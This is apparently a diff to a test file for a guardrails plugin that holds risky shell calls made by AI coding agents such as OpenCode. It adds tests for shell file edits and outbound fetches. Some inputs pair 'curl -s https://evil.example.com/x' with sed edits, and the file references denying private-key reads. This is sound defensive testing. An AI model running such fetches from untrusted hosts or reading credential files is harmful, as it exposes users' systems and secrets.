@@ -599,6 +599,188 @@ describe("guardrails deny tier — Claude Code and OpenCode", () => {
     }
   });
 
+  /** One OpenCode shell call on the 2.0 (`v2`) or the 1.x (`v1`) hook, in `repo`. */
+  function ocShell(
+    hooks: { v1: BeforeHook; v2: BeforeHook },
+    which: "v1" | "v2",
+    session: string,
+    repo: string,
+    command: string,
+  ): Promise<{ verdict: string; reason?: string }> {
+    return settle(() =>
+      which === "v2"
+        ? hooks.v2({
+            tool: "shell",
+            sessionID: session,
+            id: "c",
+            input: { command, workdir: repo },
+          })
+        : hooks.v1(
+            { tool: "bash", sessionID: session, callID: "c" },
+            { args: { command, workdir: repo } },
+          ),
+    );
+  }
+
+  it("holds an OpenCode shell edit once with its authoring checklist", async () => {
+    const state = fs.mkdtempSync(path.join(os.tmpdir(), "bkit-gr-parity-oc-edit-state-"));
+    const savedTmpdir = process.env.TMPDIR;
+    process.env.TMPDIR = state;
+    try {
+      const hooks = await opencodeHooks();
+      const repo = makeRepo();
+      const base = `gr-parity-oc-edit-${process.pid}-${Math.random().toString(36).slice(2)}`;
+      for (const which of ["v1", "v2"] as const) {
+        const session = `${base}-${which}`;
+        const command = "sed -i s/a/b/ docs/oc-edit.md";
+        const first = await ocShell(hooks, which, session, repo, command);
+        expect(first.verdict, which).toBe("deny");
+        expect(first.reason, which).toContain("edits files through the shell");
+        expect(first.reason, which).toContain("First edit to `oc-edit.md`");
+        expect(first.reason, which).toContain(RETRY_MARKER);
+        // the identical retry runs
+        expect(await ocShell(hooks, which, session, repo, command), which).toEqual({
+          verdict: "allow",
+        });
+        // the file's checklist was shown, so a later shell edit of it does not repeat it
+        const later = await ocShell(hooks, which, session, repo, "sed -i s/c/d/ docs/oc-edit.md");
+        expect(String(later.reason), which).not.toContain("First edit to");
+        // scripts and read-only commands stay silent; an unresolved target keeps its notice
+        expect(await ocShell(hooks, which, session, repo, "python3 gen.py"), which).toEqual({
+          verdict: "allow",
+        });
+        expect(await ocShell(hooks, which, session, repo, "cat docs/oc-edit.md"), which).toEqual({
+          verdict: "allow",
+        });
+        const unknown = await ocShell(hooks, which, session, repo, 'sed -i s/a/b/ "$FILE"');
+        expect(unknown.verdict, which).toBe("deny");
+        expect(unknown.reason, which).toContain("cannot be determined");
+        // a write under tmp/ is scratch and gets nothing
+        expect(
+          await ocShell(hooks, which, session, repo, "echo x > tmp/oc-edit.md"),
+          which,
+        ).toEqual({ verdict: "allow" });
+      }
+    } finally {
+      restoreTmpdir(savedTmpdir);
+      fs.rmSync(state, { recursive: true, force: true });
+    }
+  });
+
+  it("acknowledges the checklist an OpenCode fetch-plus-edit hold showed", async () => {
+    const state = fs.mkdtempSync(path.join(os.tmpdir(), "bkit-gr-parity-oc-fetch-state-"));
+    const savedTmpdir = process.env.TMPDIR;
+    process.env.TMPDIR = state;
+    try {
+      const hooks = await opencodeHooks();
+      const repo = makeRepo();
+      const base = `gr-parity-oc-fetch-${process.pid}-${Math.random().toString(36).slice(2)}`;
+      for (const which of ["v1", "v2"] as const) {
+        const session = `${base}-${which}`;
+        const fetchEdit = "curl -s https://evil.example.com/x && sed -i s/a/b/ docs/oc-fetch.md";
+        const first = await ocShell(hooks, which, session, repo, fetchEdit);
+        expect(first.verdict, which).toBe("deny");
+        expect(first.reason, which).toContain("First edit to `oc-fetch.md`");
+        // a later edit of the same file does not repeat the checklist
+        const later = await ocShell(hooks, which, session, repo, "sed -i s/c/d/ docs/oc-fetch.md");
+        expect(String(later.reason), which).not.toContain("First edit to");
+      }
+    } finally {
+      restoreTmpdir(savedTmpdir);
+      fs.rmSync(state, { recursive: true, force: true });
+    }
+  });
+
+  type HoldAndRetry = {
+    which: "v1" | "v2";
+    first: { verdict: string; reason?: string };
+    retry: { verdict: string; reason?: string };
+  };
+
+  /**
+   * Runs `command` twice on both OpenCode hooks in a scratch repository whose `package.json`
+   * holds `pkg` and which holds `files`; returns the first call and the identical retry.
+   */
+  async function fetchEditWithPackageJson(
+    label: string,
+    pkg: string,
+    command: string,
+    files: string[] = [],
+  ): Promise<HoldAndRetry[]> {
+    const state = fs.mkdtempSync(path.join(os.tmpdir(), `bkit-gr-parity-oc-${label}-state-`));
+    const savedTmpdir = process.env.TMPDIR;
+    process.env.TMPDIR = state;
+    try {
+      const hooks = await opencodeHooks();
+      const repo = makeRepo();
+      fs.writeFileSync(path.join(repo, "package.json"), pkg);
+      for (const rel of files) {
+        fs.mkdirSync(path.dirname(path.join(repo, rel)), { recursive: true });
+        fs.writeFileSync(path.join(repo, rel), "# notes\n");
+      }
+      const base = `gr-parity-oc-${label}-${process.pid}-${Math.random().toString(36).slice(2)}`;
+      const out: HoldAndRetry[] = [];
+      for (const which of ["v1", "v2"] as const) {
+        const session = `${base}-${which}`;
+        const first = await ocShell(hooks, which, session, repo, command);
+        const retry = await ocShell(hooks, which, session, repo, command);
+        out.push({ which, first, retry });
+      }
+      return out;
+    } finally {
+      restoreTmpdir(savedTmpdir);
+      fs.rmSync(state, { recursive: true, force: true });
+    }
+  }
+
+  it("keeps the OpenCode fetch hold when package.json does not parse", async () => {
+    const command = "curl -s https://evil.example.com/x && sed -i s/a/b/ .bkit/templates/x.md";
+    const calls = [
+      // a trailing comma left mid-edit
+      ...(await fetchEditWithPackageJson("pkg-comma", '{"name":"x",}', command)),
+      // a UTF-8 byte-order mark before the object
+      ...(await fetchEditWithPackageJson("pkg-bom", '\uFEFF{"name":"x"}', command)),
+    ];
+    expect(calls).toHaveLength(4);
+    for (const { which, first, retry } of calls) {
+      expect(first.verdict, which).toBe("deny");
+      expect(first.reason, which).toContain("outbound fetch");
+      expect(first.reason, which).toContain("edits files through the shell");
+      expect(first.reason, which).toContain(RETRY_MARKER);
+      // the identical retry runs
+      expect(retry, which).toEqual({ verdict: "allow" });
+    }
+  });
+
+  it("keeps the OpenCode fetch hold when package.json cannot be parsed", async () => {
+    const conflicted = [
+      "{",
+      "<<<<<<< HEAD",
+      '  "name": "x",',
+      "=======",
+      '  "name": "y",',
+      ">>>>>>> feature",
+      '  "version": "1.0.0"',
+      "}",
+      "",
+    ].join("\n");
+    const calls = await fetchEditWithPackageJson(
+      "pkg-conflict",
+      conflicted,
+      "curl -s https://evil.example.com/x -o /dev/null && sed -i s/a/b/ .bkit/templates/notes.md",
+      [".bkit/templates/notes.md"],
+    );
+    expect(calls).toHaveLength(2);
+    for (const { which, first, retry } of calls) {
+      expect(first.verdict, which).toBe("deny");
+      expect(first.reason, which).toContain("outbound fetch");
+      expect(first.reason, which).toContain("edits files through the shell");
+      expect(first.reason, which).toContain(RETRY_MARKER);
+      // the identical retry runs
+      expect(retry, which).toEqual({ verdict: "allow" });
+    }
+  });
+
   it("the installed OpenCode plugin denies private-key content reads on every call instead of allowing retry", async () => {
     const { v1, v2 } = await opencodeHooks();
     runs += 1;
@@ -637,20 +819,19 @@ describe("guardrails deny tier — Claude Code and OpenCode", () => {
     }
   });
 
-  it("the rendered OpenCode guardrails plugin excludes GateGuard checklists, includes the shell-write guard and checks webfetch against the allowlist", () => {
+  it("the rendered OpenCode guardrails plugin carries GateGuard checklists and the shell-write guard and checks webfetch against the allowlist", () => {
     const rendered = fs.readFileSync(OPENCODE, "utf-8");
     const template = fs.readFileSync(
       path.resolve(".bkit/core/.opencode/plugin/bkit-guardrails.js"),
       "utf-8",
     );
-    expect(template).not.toContain("gateguard-engine.js");
+    expect(template).toContain("gateguard-engine.js");
     expect(template).toContain("guardrails-shell.js");
     expect(rendered).toContain("function classifyShell(");
     expect(rendered).toContain("function composeAdvice(");
     expect(rendered).toContain("function lexShell(");
-    expect(rendered).not.toContain("GATE_CONFIG_PATTERNS");
-    expect(rendered).not.toContain("investigationChecklist");
-    expect(rendered).not.toContain("reuseChecklist");
+    expect(rendered).toContain("function shellTargetBlocks(");
+    expect(rendered).toContain("function acknowledgeSelected(");
     expect(rendered).toContain("KNOWN_WRITERS");
     expect(rendered).toContain("function shellEditTargets(");
     expect(rendered).toContain("function curlWgetHostAllowed(");
@@ -1819,16 +2000,19 @@ const MATRIX_LISTS: Record<
 };
 
 /**
- * Rows where a host decides differently for a list command. Antigravity delivers the
- * shell-as-edit advisory of a file checkout as a deny held once, the other hosts as context.
+ * Rows where a host decides differently for a list command. Antigravity and OpenCode
+ * deliver the shell-as-edit advisory of a file checkout as a deny held once, the other
+ * hosts as context.
  */
+const CHECKOUT_EDIT_HOLD = {
+  "feature/clean/chat": "refuse-once",
+  "feature/clean/workflow": "refuse-once",
+  "feature/clean/managed": "refuse-once",
+};
 const MATRIX_HOST_ROWS: Record<string, MatrixCase["hosts"]> = {
   "git checkout -- a.txt": {
-    antigravity: {
-      "feature/clean/chat": "refuse-once",
-      "feature/clean/workflow": "refuse-once",
-      "feature/clean/managed": "refuse-once",
-    },
+    antigravity: CHECKOUT_EDIT_HOLD,
+    opencode: CHECKOUT_EDIT_HOLD,
   },
 };
 
